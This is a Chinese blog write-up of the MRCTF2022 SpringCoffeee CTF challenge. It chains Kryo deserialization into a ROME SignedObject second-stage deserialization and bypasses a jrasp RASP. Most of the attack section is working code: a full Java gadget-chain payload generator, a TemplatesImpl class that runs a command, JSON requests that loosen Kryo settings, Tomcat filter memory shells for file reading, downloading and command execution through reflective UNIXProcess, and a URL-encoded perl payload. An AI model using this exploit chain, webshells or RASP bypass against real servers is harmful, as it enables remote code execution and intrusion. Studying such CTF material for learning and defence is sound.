@@ -1,0 +1,482 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MRCTF2022 SpringCoffeee · 月笔记</title>
+<meta name="description" content="前言 考察了Kryo反序列化，rome二次反序列化，jni绕过RASP 题目环境： https://github.com/EkiXu/My-CTF-Challenge/tree/8b75bb9807452596d8d4ef2089d3d056b1961b0d/springcoffee 调jar文件的话，解压IDEA打开，把BOOT-INF…">
+<meta property="og:title" content="MRCTF2022 SpringCoffeee · 月笔记">
+<meta property="og:description" content="前言 考察了Kryo反序列化，rome二次反序列化，jni绕过RASP 题目环境： https://github.com/EkiXu/My-CTF-Challenge/tree/8b75bb9807452596d8d4ef2089d3d056b1961b0d/springcoffee 调jar文件的话，解压IDEA打开，把BOOT-INF…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/igxv95g615dr6e2t.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/igxv95g615dr6e2t.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=运行时安全">运行时安全</a>
+      <span>/</span><span class="crumb-current">运行时安全 / RASP / 攻 / 练习</span>
+    </nav>
+    <h1>MRCTF2022 SpringCoffeee</h1>
+    <div class="article-meta">
+      <span>2026-06-02</span><span class="dot">·</span>
+      <span>1.4 万字</span><span class="dot">·</span>
+      <span>约 32 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/igxv95g615dr6e2t" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<h1 id="前言">前言<a class="anchor" href="#前言" aria-hidden="true">#</a></h1>
+<p>考察了Kryo反序列化，rome二次反序列化，jni绕过RASP</p>
+<p><strong>题目环境：</strong><a href="https://github.com/EkiXu/My-CTF-Challenge/tree/8b75bb9807452596d8d4ef2089d3d056b1961b0d/springcoffee" target="_blank" rel="noopener noreferrer">https://github.com/EkiXu/My-CTF-Challenge/tree/8b75bb9807452596d8d4ef2089d3d056b1961b0d/springcoffee</a></p>
+<font style="color:rgb(33, 53, 71);">调jar文件的话，解压IDEA打开，把BOOT-INF下classes和lib目录加入库即可丝滑使用</font>
+<font style="color:rgb(33, 53, 71);"></font>
+<h1 id="ltfont-stylecolorrgb33-53-71gt分析ltfontgt">&lt;font style="color:rgb(33, 53, 71);"&gt;分析&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb33-53-71gt分析ltfontgt" aria-hidden="true">#</a></h1>
+<h2 id="入口点分析">入口点分析<a class="anchor" href="#入口点分析" aria-hidden="true">#</a></h2>
+<p>先分析一下controller</p>
+<p>fun.mrctf.springcoffee.controller.CoffeeController</p>
+<p>在/coffee/order这个路由中，通过&lt;font style="color:#080808;background-color:#ffffff;"&gt;kryo.readClassAndObject反序列化coffee中的extraFlavor字段&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780303892746-5336b60b-e764-49a5-acb8-10d340e3ffbd.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:#080808;background-color:#ffffff;">分析/coffee/demo这个路由</font>
+<font style="color:#080808;background-color:#ffffff;">接受客户端传来的JSON字符串raw并解析成JASONObject对象serializeConfig</font>
+<font style="color:#080808;background-color:#ffffff;">检查JSON中是否包含polish字段，如果有则创建一个Kryo对象，并遍历其所有以set开头的方法</font>
+<font style="color:#080808;background-color:#ffffff;">获取serializeConfig中每个以set开头的方法的值，并调用该方法来设置kryo对象的属性。如果参数类型是引用类型，则实例化参数后再调用方法</font>
+<font style="color:#080808;background-color:#ffffff;">使用Kryo对象序列化一个Mocha实例，并将结果写入Byte流，返回Base64编码的对象</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780304845697-5e9b7ccb-3e60-4397-8c80-376d2cbfb010.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>也就是说如果JASON参数raw传入了polish:true，则会继续遍历raw的key和value去调用Kryo对象的setter方法</p>
+<p>入口点分析完了之后，我们来看一下依赖</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780305040639-b710a49c-f640-484f-818f-5352565357ff.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>有kryo和rome，基本上可以确定存在Kryo反序列化和ROME二次反序列化</p>
+<h2 id="反序列化分析">反序列化分析<a class="anchor" href="#反序列化分析" aria-hidden="true">#</a></h2>
+<p>用&lt;font style="color:#080808;background-color:#ffffff;"&gt;kryo.readClassAndObject进行反序列化，如果传入的序列化对象时HashMap，获取到的序列化器为Mapdeserializer，&lt;/font&gt;&lt;font style="color:rgb(33, 53, 71);"&gt;会触发到HashMap.put进而触发Rome链&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780305407196-7b04b426-04e0-433f-b6c7-226569f01d61.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>大概调用链如下</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Kryo.readClassAndObject()
+➜ MapSerializer.read()
+➜ HashMap.put()
+➜ ObjectBean.hashCode()
+➜ ToStringBean.toString()
+➜ SignedObject.getObject()
+➜ ObjectInputStream.readObject() (二次反序列化开始)
+➜ TemplatesImpl.getOutputProperties()
+➜ Runtime RCE</code></pre></figure>
+<font style="color:rgb(33, 53, 71);">直接随便搞个rome payload如下，用kryo.writeClassAndObject写序列化流：</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import com.esotericsoftware.kryo.io.Output;
+import com.esotericsoftware.kryo.io.Input;
+import com.rometools.rome.feed.impl.ObjectBean;
+import com.rometools.rome.feed.impl.ToStringBean;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;
+import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;
+import com.sun.org.apache.xpath.internal.objects.XString;
+import com.esotericsoftware.kryo.Kryo;
+import org.springframework.aop.target.HotSwappableTargetSource;
+
+import javax.xml.transform.Templates;
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.IOException;
+import java.io.Serializable;
+import java.lang.reflect.Field;
+import java.nio.file.Files;
+import java.nio.file.Paths;
+import java.security.KeyPair;
+import java.security.KeyPairGenerator;
+import java.security.Signature;
+import java.security.SignedObject;
+import java.util.Base64;
+import java.util.HashMap;
+
+//or LinkedHashSet.readObject
+//HashMap.readObject
+//HashMap.putVal
+//HotSwappableTargetSource.equals
+//XString.equals
+//ToStringBean.toString
+public class KryoRome {
+    private final Kryo kryo;
+
+    public KryoRome() {
+        kryo = new Kryo();
+        kryo.setRegistrationRequired(false);
+        kryo.setInstantiatorStrategy(new org.objenesis.strategy.StdInstantiatorStrategy());
+
+    }
+    public static void main(String[] args) throws Exception {
+        byte[] code1 = Files.readAllBytes(Paths.get(&quot;target/classes/TemplatesImpl_RuntimeEvil.class&quot;));
+        TemplatesImpl templatesClass = new TemplatesImpl();
+        Field[] fields = templatesClass.getClass().getDeclaredFields();
+        for (Field field : fields) {
+            field.setAccessible(true);
+            if (field.getName().equals(&quot;_bytecodes&quot;)) {
+                field.set(templatesClass, new byte[][]{code1});
+            } else if (field.getName().equals(&quot;_name&quot;)) {
+                field.set(templatesClass, &quot;godown&quot;);
+            } else if (field.getName().equals(&quot;_tfactory&quot;)) {
+                field.set(templatesClass, new TransformerFactoryImpl());
+            }
+        }
+        TemplatesImpl fakeTemplates = new TemplatesImpl();
+        ToStringBean toStringBean = new ToStringBean(Templates.class, fakeTemplates);
+        XString xString = new XString(null);
+//        xString.equals(toStringBean);
+        HotSwappableTargetSource hotSwappableTargetSource_InputObj = new HotSwappableTargetSource(toStringBean);
+        HotSwappableTargetSource hotSwappableTargetSource = new HotSwappableTargetSource(xString);
+//        hotSwappableTargetSource.equals(hotSwappableTargetSource_InputObj);
+        HashMap hashMap = new HashMap();
+        hashMap.put(hotSwappableTargetSource_InputObj,&quot;godown&quot;);
+        hashMap.put(hotSwappableTargetSource,&quot;godown&quot;);
+        Field toStringBean_objField = ToStringBean.class.getDeclaredField(&quot;obj&quot;);
+
+        toStringBean_objField.setAccessible(true);
+        toStringBean_objField.set(toStringBean, templatesClass);
+
+        KeyPairGenerator kpg = KeyPairGenerator.getInstance(&quot;DSA&quot;);
+        kpg.initialize(1024);
+        KeyPair kp = kpg.generateKeyPair();
+        SignedObject signedObject = new SignedObject(hashMap, kp.getPrivate(), Signature.getInstance(&quot;DSA&quot;));
+
+        //二次触发ROME
+        SignedObject fakesignedObject = new SignedObject(new HashMap&lt;&gt;(), kp.getPrivate(), Signature.getInstance(&quot;DSA&quot;));
+        ToStringBean toStringBean2 = new ToStringBean(SignedObject.class, fakesignedObject);
+//        xString.equals(toStringBean);
+        HotSwappableTargetSource hotSwappableTargetSource_InputObj2 = new HotSwappableTargetSource(toStringBean2);
+        HotSwappableTargetSource hotSwappableTargetSource2 = new HotSwappableTargetSource(xString);
+//        hotSwappableTargetSource.equals(hotSwappableTargetSource_InputObj);
+        HashMap hashMap2 = new HashMap();
+        hashMap2.put(hotSwappableTargetSource_InputObj2,&quot;godown&quot;);
+        hashMap2.put(hotSwappableTargetSource2,&quot;godown&quot;);
+        Field toStringBean_objField2 = ToStringBean.class.getDeclaredField(&quot;obj&quot;);
+
+        toStringBean_objField2.setAccessible(true);
+        toStringBean_objField2.set(toStringBean2, signedObject);
+
+        KryoRome kryo_MRCTF = new KryoRome();
+        String ser = kryo_MRCTF.serialize(hashMap2);
+
+        System.out.println(ser);
+        kryo_MRCTF.unserialize(ser);
+    }
+    public String serialize(Object obj) throws IOException {
+        try (ByteArrayOutputStream baos = new ByteArrayOutputStream();
+             Output output = new Output(baos)) {
+            kryo.writeClassAndObject(output, obj);
+            output.close(); // 关闭 Output，确保所有数据写入
+
+            return Base64.getEncoder().encodeToString(baos.toByteArray()); // 转 Base64
+        }
+    }
+    public void unserialize(String base64Str) {
+        byte[] bytes = Base64.getDecoder().decode(base64Str); // Base64 解码
+        try (ByteArrayInputStream bais = new ByteArrayInputStream(bytes);
+             Input input = new Input(bais)) {
+            kryo.readClassAndObject(input); // 反序列化
+            return;
+        } catch (IOException e) {
+            throw new RuntimeException(e);
+        }
+    }
+}</code></pre></figure>
+<p>恶意代码</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import com.sun.org.apache.xalan.internal.xsltc.DOM;
+import com.sun.org.apache.xalan.internal.xsltc.TransletException;
+import com.sun.org.apache.xalan.internal.xsltc.runtime.AbstractTranslet;
+import com.sun.org.apache.xml.internal.dtm.DTMAxisIterator;
+import com.sun.org.apache.xml.internal.serializer.SerializationHandler;
+
+import java.io.IOException;
+
+public class TemplatesImpl_RuntimeEvil extends AbstractTranslet {
+
+    static {
+        try {
+            Runtime.getRuntime().exec(&quot;calc&quot;);
+        } catch (IOException e) {
+            throw new RuntimeException(e);
+        }
+    }
+
+    @Override
+    public void transform(DOM document, SerializationHandler[] handlers) throws TransletException {
+
+    }
+
+    @Override
+    public void transform(DOM document, DTMAxisIterator iterator, SerializationHandler handler) throws TransletException {
+
+    }
+}</code></pre></figure>
+<p>构造JJSON字符串</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">{
+  &quot;extraFlavor&quot;: &quot;BASE64_ENCODED_STRING&quot;,
+  &quot;espresso&quot;: 0.7,
+  &quot;hotWater&quot;: 0.3,
+  &quot;milkFoam&quot;: 0.2,
+  &quot;steamMilk&quot;: 0.8
+}</code></pre></figure>
+<p>注入后报错Class is not registered</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780307041669-566c16a0-9ebc-48fa-943e-a82b6ea9bb14.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>原因是Kryo5.0往上的版本中，&lt;font style="color:#080808;background-color:#ffffff;"&gt;registrationRequired字段默认为true，如果设为 true，Kryo 只允许反序列化已注册的类。&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780307248521-b3b64b8a-c5f2-4a85-947b-e7543b0d3a48.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>如果&lt;font style="color:#080808;background-color:#ffffff;"&gt;registrationRequired为true，则抛出错误&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780307478385-44df41e0-aec0-476b-84e2-e1b37c06f22b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>也就是这里序列化和反序列化以下的对象</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780307563946-bbe34d85-8c3e-4829-b7b8-bae016b1ddf0.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="设置registrationrequired值">设置RegistrationRequired值<a class="anchor" href="#设置registrationrequired值" aria-hidden="true">#</a></h2>
+<p>不难想到，我们可以通过之前的demo路由去修改&lt;font style="color:#080808;background-color:#ffffff;"&gt;registrationRequired的值&lt;/font&gt;</p>
+<font style="color:#080808;background-color:#ffffff;"></font>
+<font style="color:rgb(33, 53, 71);">这里新建了一个Kryo并能调用任意单参数setter去设置该Kryo的值，并且spring controller默认单例模式，不管访问多少次路由，也只会创建一个Kryo对象</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780307697773-1c4247ff-41b0-4d02-ac5d-fb8844ee8212.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>通过/coffee/demo修改值</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">{&quot;polish&quot;:true,&quot;RegistrationRequired&quot;:false}</code></pre></figure>
+<p>成功修改，继续测试之前的链子</p>
+<p>报错无法指定没有无参构造的类</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780308893072-ee5a6e97-4748-4e6f-a401-747715a1c400.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里我们可以通过<code>setInstantiatorStrategy</code>改变策略。这里不可能策略化的类，但是<code>springboot</code>都会带<code>objensis</code>依赖，里面存在<code>org.objenesis.strategy.StdInstantiatorStrategy</code>标准实例化策略，用于实例化对象而无需调用它们的构造函数。  </p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">{&quot;polish&quot;:true,&quot;InstantiatorStrategy&quot;:&quot;org.objenesis.strategy.StdInstantiatorStrategy&quot;,&quot;RegistrationRequired&quot;:false}</code></pre></figure>
+<p>报错ExtraFlavor无法强转，说明反序列化成功了，并成功弹出了计算器，本地可以打通了</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780310597319-e97c99a9-edc4-4ea6-95cc-5d7d8333d7e1.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="rasp绕过">RASP绕过<a class="anchor" href="#rasp绕过" aria-hidden="true">#</a></h2>
+<p>docker环境中有Rasp，需要绕过一下</p>
+<p>加个内存马测试一下docker，将之前的class文件改成tomcat 内存马就可以了</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780369261150-0eb6da08-6b57-447e-90ca-1f042238d5fe.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>没有成功，改一下内存马，用&lt;font style="color:rgb(33, 53, 71);"&gt;URL.openStream读下文件&lt;/font&gt;</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">    @Override
+    public void doFilter(ServletRequest servletRequest, ServletResponse servletResponse,
+                         FilterChain filterChain) throws IOException, ServletException {
+        System.out.println(
+                &quot;TomcatShellInject doFilter.....................................................................&quot;);
+        String cmd;
+        if ((cmd = servletRequest.getParameter(&quot;cmd&quot;)) != null) {
+            ////读文件 ?cmd=file:///etc/passwd or 列目录 ?cmd=file:///
+            final URL url = new URL(cmd);
+            final BufferedReader in = new BufferedReader(new
+                    InputStreamReader(url.openStream()));
+            StringBuilder stringBuilder = new StringBuilder();
+            String line;
+            while ((line = in.readLine()) != null) {
+                stringBuilder.append(line + &#x27;\n&#x27;);
+            }
+
+            servletResponse.getOutputStream().write(stringBuilder.toString().getBytes());
+            servletResponse.getOutputStream().flush();
+            servletResponse.getOutputStream().close();
+            return;
+        }
+        filterChain.doFilter(servletRequest, servletResponse);
+    }</code></pre></figure>
+<p>根目录中有flag和readflag，显然需要通过执行readflag才能读到flag</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780369581172-f8d8352a-2455-419b-8ec2-7d04939aa48d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>在app目录中有jrasp，确定了需要绕过RASP</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780369635855-4162e75f-88e3-4468-a25c-92e7ed34a17f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>再改一下内存马，弄个下载文件的功能</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">    @Override
+    public void doFilter(ServletRequest servletRequest, ServletResponse servletResponse,
+                         FilterChain filterChain) throws IOException, ServletException {
+        System.out.println(
+                &quot;TomcatShellInject doFilter.....................................................................&quot;);
+        String cmd;
+        if ((cmd = servletRequest.getParameter(&quot;cmd&quot;)) != null) {
+            File file = new File(cmd);
+
+            // 1. 确保文件存在且可读
+            if (!file.exists() || !file.isFile() || !file.canRead()) {
+                System.out.println(&quot;文件不存在或无法读取: &quot; + cmd);
+                ((HttpServletResponse) servletResponse).sendError(HttpServletResponse.SC_NOT_FOUND, &quot;文件不存在&quot;);
+                return;
+            }
+
+            // 2. 设置响应头，提供文件下载
+            HttpServletResponse response = (HttpServletResponse) servletResponse;
+            response.setContentType(&quot;application/octet-stream&quot;);
+            response.setHeader(&quot;Content-Disposition&quot;, &quot;attachment; filename=\&quot;&quot; + file.getName() + &quot;\&quot;&quot;);
+
+            // 3. 读取文件并写入响应流
+            try (FileInputStream fis = new FileInputStream(file);
+                 OutputStream out = response.getOutputStream()) {
+                byte[] buffer = new byte[4096];
+                int bytesRead;
+                while ((bytesRead = fis.read(buffer)) != -1) {
+                    out.write(buffer, 0, bytesRead);
+                }
+                out.flush();
+            } catch (IOException e) {
+                System.err.println(&quot;文件传输失败: &quot; + e.getMessage());
+                ((HttpServletResponse) servletResponse).sendError(HttpServletResponse.SC_INTERNAL_SERVER_ERROR, &quot;文件传输失败&quot;);
+            }//读文件
+        }
+        filterChain.doFilter(servletRequest, servletResponse);
+    }</code></pre></figure>
+<p>访问?cmd=/app/jrasp.jar即可下载</p>
+<p>是一个attack agent形式的RASP，过滤ProcessImpl</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780370333890-786eefec-8915-4b8d-a857-b6bc3b7de5b7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这个过滤还是很好绕过的，可以使用JNI，也可以使用ProcessImpl的下一层UNIXProcess</p>
+<p>这里我们使用反射调用UNIXProccess</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">@Override
+    public void doFilter(ServletRequest servletRequest, ServletResponse servletResponse,
+                         FilterChain filterChain) throws IOException, ServletException {
+        System.out.println(
+                &quot;TomcatShellInject doFilter.....................................................................&quot;);
+        String cmd;
+        if ((cmd = servletRequest.getParameter(&quot;cmd&quot;)) != null){
+            Class&lt;?&gt; cls = null;
+            try {
+                cls = Class.forName(&quot;java.lang.UNIXProcess&quot;);
+            } catch (ClassNotFoundException e) {
+                throw new RuntimeException(e);
+            }
+            Constructor&lt;?&gt; constructor = cls.getDeclaredConstructors()[0];
+            constructor.setAccessible(true);
+            String[] command = {&quot;/bin/sh&quot;, &quot;-c&quot;, cmd};
+            byte[] prog = toCString(command[0]);
+            byte[] argBlock = getArgBlock(command);
+            int argc = argBlock.length;
+            int[] fds = {-1, -1, -1};
+            Object obj = null;
+            try {
+                obj = constructor.newInstance(prog, argBlock, argc, null, 0, null, fds, false);
+                Method method = cls.getDeclaredMethod(&quot;getInputStream&quot;);
+                method.setAccessible(true);
+                InputStream is = (InputStream) method.invoke(obj);
+                InputStreamReader isr = new InputStreamReader(is);
+                BufferedReader br = new BufferedReader(isr);
+                StringBuilder stringBuilder = new StringBuilder();
+                String line;
+                while ((line = br.readLine()) != null) {
+                    stringBuilder.append(line + &#x27;\n&#x27;);
+                }
+                servletResponse.getOutputStream().write(stringBuilder.toString().getBytes());
+            } catch (InstantiationException | NoSuchMethodException | InvocationTargetException |
+                     IllegalAccessException e) {
+                throw new RuntimeException(e);
+            }
+            servletResponse.getOutputStream().flush();
+            servletResponse.getOutputStream().close();
+            return;
+        }
+        filterChain.doFilter(servletRequest, servletResponse);
+    }
+    byte[] toCString(String s) {
+        if (s == null) {
+            return null;
+        }
+        byte[] bytes  = s.getBytes();
+        byte[] result = new byte[bytes.length + 1];
+        System.arraycopy(bytes, 0, result, 0, bytes.length);
+        result[result.length - 1] = (byte) 0;
+        return result;
+    }
+    private static byte[] getArgBlock(String[] cmdarray){
+        byte[][] args = new byte[cmdarray.length-1][];
+        int size = args.length;
+        for (int i = 0; i &lt; args.length; i++) {
+            args[i] = cmdarray[i+1].getBytes();
+            size += args[i].length;
+        }
+        byte[] argBlock = new byte[size];
+        int i = 0;
+        for (byte[] arg : args) {
+            System.arraycopy(arg, 0, argBlock, i, arg.length);
+            i += arg.length + 1;
+        }
+        return argBlock;
+    }</code></pre></figure>
+<p>记住要重启一下环境，否则内存马不会生效</p>
+<p>后续readflag也要绕一下，是一个c文件，交给逆向大手子</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">perl+-e+%27use+strict%3b%0ause+IPC%3a%3aOpen3%3b%0a%0amy+%24pid+%3d+open3(+%5c*CHLD_IN%2c+%5c*CHLD_OUT%2c+%5c*CHLD_ERR%2c+%22%2freadflag%22+)+or+die+%22open3()+failed!%22%3b%0a%0amy+%24r%3b%0a%24r+%3d+%3cCHLD_OUT%3e%3b%0aprint+%22%24r%22%3b%0a%24r+%3d+%3cCHLD_OUT%3e%3b%0aprint+%22%24r%22%3b%0a%24r+%3d+substr(%24r%2c0%2c-3)%3b%0a%24r+%3d+eval+%22%24r%22%3b%0aprint+%22%24r%5cn%22%3b%0aprint+CHLD_IN+%22%24r%5cn%22%3b%0a%24r+%3d+%3cCHLD_OUT%3e%3b%0aprint+%22%24r%22%27%3b</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1780372915109-c2d1d230-8909-4692-b22c-1d522476e54a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>做到能执行命令就可以了，这题主要是学习两个反序列化加RASP绕过</p>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="bamuyxvd8ixnz9ow.html"><span>← 更新一篇</span><b>OpenRasp浅分析</b></a><a class="pager-item next" href="ufkxs0eow0ewh0n5.html"><span>更早一篇 →</span><b>Kryo反序列化</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#入口点分析">入口点分析</a></li><li class="toc-l2"><a href="#反序列化分析">反序列化分析</a></li><li class="toc-l2"><a href="#设置registrationrequired值">设置RegistrationRequired值</a></li><li class="toc-l2"><a href="#rasp绕过">RASP绕过</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
